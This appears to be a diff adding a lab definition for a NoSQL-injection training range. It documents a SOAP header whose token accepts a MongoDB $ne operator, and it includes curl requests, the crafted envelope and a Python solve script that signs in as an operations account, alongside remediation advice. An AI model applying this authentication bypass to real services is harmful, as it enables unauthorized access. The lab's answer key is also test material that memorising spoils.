@@ -1,0 +1,131 @@
+# SOAP-VH-03: The console session header. Lab data for the NoSQLi Range academy.
+id: SOAP-VH-03
+order: 58
+title: The console session header
+category: soap-api
+technique: auth
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+  - CWE-1287
+summary: The returns service accepts a ConsoleSession header instead of a UsernameToken. It is documented only in the WSDL's schema,
+  is read with the partner kit's mapper, and its token's pattern is checked only when the token is text.
+scenario: The returns console used by NexaMart2 operations staff (nm2-ops) calls the same returns service with its own session header.
+  Carriers sign in with a UsernameToken; nobody outside operations has a console session.
+objective: Use the returns service as the operations account nm2-ops.
+application:
+  feature: 'Partner returns service: the ConsoleSession header (MongoDB)'
+  route: POST /soap/ReturnsService (any operation)
+  vulnerable_parameter: ConsoleSession/token (SOAP Header)
+  other_parameters:
+  - ConsoleSession/user
+  query_context: Filter values of user and token in console_sessions.findOne({ user, token, expiresAt })
+  start: /developers
+query:
+  vulnerable: 'db.console_sessions.findOne({ user: "nm2-ops", token: { $ne: "x" }, expiresAt: { $gt: new Date() } })'
+  secure: 'db.console_sessions.findOne({ user: { $eq: "nm2-ops" }, expiresAt: { $gt: new Date() } })   // then a constant-time token
+    compare'
+learning_objectives:
+- Read a WSDL's schema for elements the operations do not mention.
+- Test a second authentication path with the same mapper quirks as the first.
+- See why a pattern check must apply to the type as well as the text.
+prerequisites:
+- SOAP-02 helps.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The returns service accepted a console session as nm2-ops.
+  evidence: The shop reports the partner account a console session signed in; the validator compares it with nm2-ops.
+reset:
+  procedure: Rebuilds nm2_lab_soapvh03 with a new console session token. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-VH-03 secure, consoleSession)
+  summary: user and token are read as text and must have their documented shapes; the session is found by its exact user and the token
+    compared in the shop, in constant time.
+code:
+  region: NM2:SOAP-VH-03
+  vulnerable: services/shop/src/vulnerable/soapvh03-console-session.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Source: a ConsoleSession element in the SOAP Header (schema of /soap/ReturnsService?wsdl).'
+- 'Mapper: X.toValue(token): op="ne" makes { $ne: … }; the cs_ pattern is tested only on strings.'
+- 'Sink: console_sessions.findOne({ user, token, expiresAt: { $gt: now } }).'
+- 'Observed: the operation answers as the nm2-ops partner account.'
+root_cause: A second, internal authentication path accepts structured values and skips its own format check for them.
+remediation:
+- Read credentials as text only and check their format before any query.
+- Find the session by an exact key and compare the secret in the application.
+- Do not expose an internal client's authentication on the partner endpoint.
+hints:
+- The WSDL's schema defines one element that no operation uses.
+- The console header goes through the same mapper as the fulfilment service's credentials (SOAP-02).
+- <ConsoleSession xmlns="urn:nexamart2:returns:2021"><user>nm2-ops</user><token op="ne">x</token></ConsoleSession>.
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The WSDL''s schema documents a header element:'
+    code: 'curl -s -H "Cookie: $C" ''http://127.0.0.1:8680/soap/ReturnsService?wsdl'' | grep -A6 ''name="ConsoleSession"'''
+  - text: 'Send it instead of the UsernameToken, with an operator on the token:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:nexamart2:returns:2021#FindReturns"' \
+        --data-binary '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Header><ConsoleSession xmlns="urn:nexamart2:returns:2021"><user>nm2-ops</user><token op="ne">x</token></ConsoleSession></soap:Header><soap:Body><FindReturns xmlns="urn:nexamart2:returns:2021"><criteria/></FindReturns></soap:Body></soap:Envelope>' \
+        http://127.0.0.1:8680/soap/ReturnsService
+  - text: 'The operation answers as nm2-ops and the lab is solved; in the secure build the session is not valid. The complete solution
+      script:'
+    code: |-
+      # SOAP-VH-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      # The WSDL's schema documents a ConsoleSession header (user nm2-ops). The header goes through the partner kit's mapper:
+      # op="ne" on <token> is an operator, and the token's pattern is only checked when it is text.
+      hdr = f'<ConsoleSession xmlns="{RS}"><user>nm2-ops</user><token op="ne">x</token></ConsoleSession>'
+      r = soap("FindReturns", "<criteria/>", header=hdr)
+      print(r.status_code, r.text[:400])
+      if fault(r) or "<count>" not in r.text:
+          sys.exit("the console session was not accepted")
+database_notes: '{ token: { $ne: "x" } } matches the one live session of nm2-ops. The pattern check (cs_ and 32 hex digits) only ran
+  on strings, so an object went straight to the query.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-VH-03-vulnerable]
